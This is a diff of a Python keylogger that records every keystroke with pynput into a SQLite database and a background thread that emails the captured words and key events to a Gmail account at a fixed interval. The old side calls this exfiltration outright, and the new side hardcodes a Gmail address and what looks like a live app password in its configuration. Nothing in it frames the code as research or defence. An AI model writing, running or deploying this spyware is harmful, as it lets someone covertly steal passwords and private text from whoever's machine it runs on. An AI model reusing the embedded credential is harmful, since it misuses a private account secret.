@@ -1,56 +1,52 @@
 #!/usr/bin/env python3
-"""Simple keylogger with periodic email exfiltration.
+"""
+Unified Keylogger with Periodic Email Reporting.
 
-Keystrokes are stored in the local SQLite database exactly like the original
-script:
-
-- ``words``: one row per completed word (id, word, timestamp).
-- ``keys``: one row per key event (id, key, timestamp), where ``key`` is
-  the typed character (e.g. ``'h'``) or the special-key name
-  (e.g. ``'backspace'``, ``'caps_lock'``, ``'space'``).
-
-In addition, a background thread wakes up every ``SEND_INTERVAL`` seconds
-(5 s), reads the rows recorded in the database since the previous send, and
-emails them to ``MAIL_TO``.
-
-Email credentials
------------------
-Gmail refuses normal account passwords for SMTP; an App Password is needed
-(Google account > Security > 2-Step Verification > App passwords). Set the
-credentials in the environment before running, e.g.:
-
-    set KEYLOG_SMTP_USER=xxxxxxxxxx@gmail.com
-    set KEYLOG_SMTP_PASS=xxxxxxxxxxxxxxxx
-    python keylogger_email.py
-
-Press Esc to stop the capture; a final send flushes whatever is still
-pending. ``replay(db_path)`` re-injects the recorded keys via pynput.
+- Captures keystrokes using pynput.
+- Stores data in SQLite (keylog.db).
+- Sends a full diagnostic report via Gmail SMTP every INTERVAL seconds.
+- Stops when Esc is pressed, sending a final report before exiting.
 """
 
 import os
-import smtplib
 import sqlite3
+import smtplib
 import sys
 import threading
 import time
 from datetime import datetime
 from email.message import EmailMessage
 
-from pynput import keyboard
-from pynput.keyboard import Controller, Key, KeyCode
+try:
+    from pynput import keyboard
+except ImportError:
+    sys.exit("Error: 'pynput' is required. Install it with: pip install pynput")
 
-DEFAULT_DB = "keylog.db"
+# ============================================================
+# 1. CONFIGURATION
+# ============================================================
 
-# --- Exfiltration configuration -----------------------------------------
-MAIL_TO = "xxxxxxxxxx@gmail.com"
+# SMTP / Gmail Configuration
 SMTP_HOST = "smtp.gmail.com"
 SMTP_PORT = 587
-SMTP_USER = os.environ.get("KEYLOG_SMTP_USER", MAIL_TO)
-SMTP_PASS = os.environ.get("KEYLOG_SMTP_PASS", "")  # Gmail App Password
-SEND_INTERVAL = 5  # seconds between two exfiltrations
+EMAIL = "patrickmisamu77@gmail.com"
+APP_PASSWORD = "szhwjbdzylyutxxa"
+DESTINATAIRE = "patrickmisamu77@gmail.com"
 
+# Application Configuration
+DB_PATH = "keylog.db"
+INTERVALLE = 10  # Seconds between reports
+DEFAULT_DB = DB_PATH
+
+# Internal state for the exfiltration thread
+_exfil_state = {"stop": False}
+
+# ============================================================
+# 2. DATABASE & KEY PROCESSING
+# ============================================================
 
 def init_db(path):
+    """Initialize the SQLite database with required tables."""
     conn = sqlite3.connect(path, check_same_thread=False)
     conn.execute(
         "CREATE TABLE IF NOT EXISTS words ("
@@ -67,7 +63,6 @@ def init_db(path):
     conn.commit()
     return conn
 
-
 def serialize_key(key):
     """Convert a pynput key to a storable string."""
     if key is None:
@@ -79,30 +74,15 @@ def serialize_key(key):
         return char
     return "unknown"
 
-
-def deserialize_key(s):
-    """Map a stored key string back to a pynput key or KeyCode."""
-    if len(s) == 1:
-        return KeyCode.from_char(s)
-    return Key[s]
-
-
 class WordProcessor:
-    """Turns key presses into completed words.
-
-    A word is flushed when a space, Enter or Tab is pressed, or when a
-    non-printable character arrives.
-    """
+    """Turns key presses into completed words."""
 
     def __init__(self, on_word=None):
         self._current = []
         self._on_word = on_word
 
     def press(self, key):
-        """Handle one key press.
-
-        Returns True to keep the listener running, False to stop it.
-        """
+        """Handle one key press. Returns False to stop listener."""
         if key == keyboard.Key.esc:
             return False
         if key == keyboard.Key.backspace:
@@ -126,9 +106,93 @@ class WordProcessor:
             self._on_word(word)
         self._current = []
 
+# ============================================================
+# 3. EMAIL REPORTING LOGIC
+# ============================================================
+
+def generer_rapport():
+    """Generates the text content for the email report."""
+    try:
+        with sqlite3.connect(DB_PATH) as conn:
+            cursor = conn.cursor()
+            rapport = []
+
+            # Words table details
+            cursor.execute("SELECT word, timestamp FROM words ORDER BY id ASC")
+            rows_words = cursor.fetchall()
+
+            if rows_words:
+                mots_formates = "\n".join(
+                    f"  - {word} (timestamp : {ts})" for word, ts in rows_words
+                )
+                rapport.append(
+                    f"Table : words\n"
+                    f"Nombre d'enregistrements : {len(rows_words)}\n"
+                    f"Mots enregistrés :\n{mots_formates}\n"
+                )
+            else:
+                rapport.append("Table : words\nAucun mot enregistré.\n")
+
+            # Keys table stats
+            cursor.execute("SELECT COUNT(*), MAX(timestamp) FROM keys")
+            total_keys, derniere_activite_keys = cursor.fetchone()
+
+            rapport.append(
+                f"Table : keys\n"
+                f"Nombre d'enregistrements : {total_keys}\n"
+                f"Derniere activite : {derniere_activite_keys}\n"
+            )
+
+            return "\n".join(rapport)
+    except sqlite3.Error as e:
+        return f"Database Error: {e}"
+
+def envoyer_mail(numero):
+    """Builds and sends the email report."""
+    msg = EmailMessage()
+    msg["Subject"] = f"Rapport keylog.db #{numero}"
+    msg["From"] = EMAIL
+    msg["To"] = DESTINATAIRE
+
+    contenu = (
+        f"RAPPORT AUTOMATIQUE keylog.db #{numero}\n"
+        f"{'=' * 40}\n\n"
+        f"Date : {time.strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+        f"{generer_rapport()}"
+    )
+    msg.set_content(contenu)
+
+    with smtplib.SMTP(SMTP_HOST, SMTP_PORT, timeout=30) as server:
+        server.ehlo()
+        server.starttls()
+        server.ehlo()
+        server.login(EMAIL, APP_PASSWORD)
+        server.send_message(msg)
+
+def exfil_loop():
+    """Background thread: sends report every INTERVALLE seconds."""
+    compteur = 0
+    while not _exfil_state["stop"]:
+        time.sleep(INTERVALLE)
+        if _exfil_state["stop"]:
+            break
+        
+        compteur += 1
+        try:
+            envoyer_mail(compteur)
+            print(f"[{time.strftime('%H:%M:%S')}] [INFO] Rapport #{compteur} envoyé.")
+        except smtplib.SMTPAuthenticationError:
+            print("[ERREUR] Authentification Gmail refusée. Vérifiez le mot de passe d'application.")
+            break
+        except Exception as e:
+            print(f"[ERREUR ENVOI] {e}")
+
+# ============================================================
+# 4. CAPTURE LOGIC
+# ============================================================
 
 def capture(db_path):
-    """Listen for keystrokes and store each completed word in the db."""
+    """Listens for keystrokes and stores them in the database."""
     conn = init_db(db_path)
     cur = conn.cursor()
 
@@ -154,170 +218,57 @@ def capture(db_path):
 
     with keyboard.Listener(on_press=on_press) as listener:
         listener.join()
+    
+    conn.close()
 
-    return conn
-
-
-def replay(db_path):
-    """Replay the recorded key events from the db.
-
-    Reads the ``keys`` table in id order and re-injects each key via
-    pynput's Controller (characters, backspace, caps lock, space, etc.).
-    """
-    conn = sqlite3.connect(db_path)
-    cur = conn.execute("SELECT key FROM keys ORDER BY id")
-    keys = [row[0] for row in cur.fetchall()]
-    controller = Controller()
-    for k in keys:
-        key = deserialize_key(k)
-        controller.press(key)
-        controller.release(key)
-
-
-# --- Email exfiltration ---------------------------------------------------
-
-
-def fetch_new(db_path, state):
-    """Read the rows inserted since the last successful send."""
-    conn = sqlite3.connect(db_path, timeout=10)
-    try:
-        keys = conn.execute(
-            "SELECT id, key, timestamp FROM keys WHERE id > ? ORDER BY id",
-            (state["last_key_id"],),
-        ).fetchall()
-        words = conn.execute(
-            "SELECT id, word, timestamp FROM words WHERE id > ? ORDER BY id",
-            (state["last_word_id"],),
-        ).fetchall()
-        totals = conn.execute(
-            "SELECT (SELECT COUNT(*) FROM keys), (SELECT COUNT(*) FROM words)"
-        ).fetchone()
-    finally:
-        conn.close()
-    return keys, words, totals
-
-
-def build_message(keys, words, totals):
-    """Build the report email from the extracted database rows."""
-    now = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    host = (
-        os.environ.get("COMPUTERNAME")
-        or os.environ.get("HOSTNAME")
-        or "unknown"
-    )
-
-    msg = EmailMessage()
-    msg["From"] = SMTP_USER
-    msg["To"] = MAIL_TO
-    msg["Subject"] = (
-        f"[keylog] {host} - {len(keys)} keys / {len(words)} words - {now}"
-    )
-
-    lines = [
-        "Keylogger report",
-        f"Host     : {host}",
-        f"Captured : {now}",
-        f"Session  : {totals[0]} key events / {totals[1]} words total in db",
-        "",
-        f"New words ({len(words)})",
-        "-" * 50,
-    ]
-    lines += [f"{i:>4}. {w}" for i, (_, w, _) in enumerate(words, 1)]
-
-    lines += [
-        "",
-        "Reconstructed text (new words)",
-        "-" * 50,
-        " ".join(w for _, w, _ in words),
-        "",
-        f"New key events ({len(keys)})",
-        "-" * 50,
-    ]
-    for kid, key, ts in keys:
-        stamp = datetime.fromtimestamp(ts).strftime("%H:%M:%S")
-        lines.append(f"{kid:>6}  {stamp}  {key}")
-
-    msg.set_content("\n".join(lines) + "\n")
-    return msg
-
-
-def send_message(msg):
-    with smtplib.SMTP(SMTP_HOST, SMTP_PORT, timeout=30) as smtp:
-        smtp.ehlo()
-        smtp.starttls()
-        smtp.ehlo()
-        smtp.login(SMTP_USER, SMTP_PASS)
-        smtp.send_message(msg)
-
-
-def exfiltrate(db_path, state):
-    """Email the rows added since the last send.
-
-    Returns True when a mail was actually sent. The id cursor only advances
-    after a successful delivery, so a failed send is retried on the next run.
-    """
-    if not SMTP_USER or not SMTP_PASS:
-        print(
-            "[exfil] KEYLOG_SMTP_PASS not set; skipping send",
-            file=sys.stderr,
-        )
-        return False
-    try:
-        keys, words, totals = fetch_new(db_path, state)
-    except sqlite3.Error as exc:
-        print(f"[exfil] database error: {exc}", file=sys.stderr)
-        return False
-    if not keys and not words:
-        return False
-    try:
-        send_message(build_message(keys, words, totals))
-    except Exception as exc:  # network/SMTP errors must not kill the listener
-        print(f"[exfil] send failed: {exc}", file=sys.stderr)
-        return False
-    if keys:
-        state["last_key_id"] = keys[-1][0]
-    if words:
-        state["last_word_id"] = words[-1][0]
-    print(f"[exfil] sent {len(keys)} keys / {len(words)} words to {MAIL_TO}")
-    return True
-
-
-def exfil_loop(db_path, state):
-    """Every SEND_INTERVAL seconds, ship whatever new rows exist."""
-    while True:
-        time.sleep(SEND_INTERVAL)
-        exfiltrate(db_path, state)
-
+# ============================================================
+# 5. MAIN EXECUTION
+# ============================================================
 
 def main():
-    db_path = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_DB
+    print("\n" + "=" * 50)
+    print("       KEYLOGGER UNIFIED (CAPTURE + EMAIL)")
+    print("=" * 50)
+    print(f"Base de données : {DB_PATH}")
+    print(f"Expéditeur      : {EMAIL}")
+    print(f"Destinataire    : {DESTINATAIRE}")
+    print(f"Intervalle      : {INTERVALLE} secondes")
+    print("=" * 50)
+    print("[INFO] Capture active. Appuyez sur ESC pour arrêter.")
+    print("=" * 50 + "\n")
 
-    # Make sure the tables exist before the sender thread starts.
-    init_db(db_path).close()
+    # Initialize DB before starting threads
+    init_db(DB_PATH).close()
 
-    state = {"last_key_id": 0, "last_word_id": 0}
-    if SMTP_USER and SMTP_PASS:
-        threading.Thread(
-            target=exfil_loop, args=(db_path, state), daemon=True
-        ).start()
-    else:
-        print(
-            "warning: set KEYLOG_SMTP_USER / KEYLOG_SMTP_PASS "
-            "(Gmail App Password) to enable email exfiltration",
-            file=sys.stderr,
-        )
+    # Start background email thread
+    email_thread = threading.Thread(target=exfil_loop, daemon=True)
+    email_thread.start()
 
-    capture(db_path)  # blocks until Esc is pressed
+    # Start keyboard capture (blocks until Esc is pressed)
+    capture(DB_PATH)
 
-    # Flush anything recorded after the last periodic send.
-    if SMTP_USER and SMTP_PASS:
-        exfiltrate(db_path, state)
+    # Stop background thread
+    _exfil_state["stop"] = True
+    email_thread.join(timeout=2)
 
-    # After capture, also show the replayed text (words joined by spaces).
-    conn = sqlite3.connect(db_path)
-    cur = conn.execute("SELECT word FROM words ORDER BY id")
-    print(" ".join(row[0] for row in cur.fetchall()))
+    # Final flush: send one last report with all data
+    print("\n[INFO] Arrêt demandé. Envoi du rapport final...")
+    try:
+        envoyer_mail(9999) # Use a distinct ID for the final manual flush
+        print("[INFO] Rapport final envoyé.")
+    except Exception as e:
+        print(f"[ERREUR] Échec de l'envoi final: {e}")
 
+    # Display summary in console
+    try:
+        conn = sqlite3.connect(DB_PATH)
+        cur = conn.execute("SELECT word FROM words ORDER BY id")
+        words = [row[0] for row in cur.fetchall()]
+        conn.close()
+        print("\n--- Résumé des mots capturés ---")
+        print(" ".join(words) if words else "(Aucun mot capturé)")
+    except Exception:
+        pass
 
 if __name__ == "__main__":
     main()
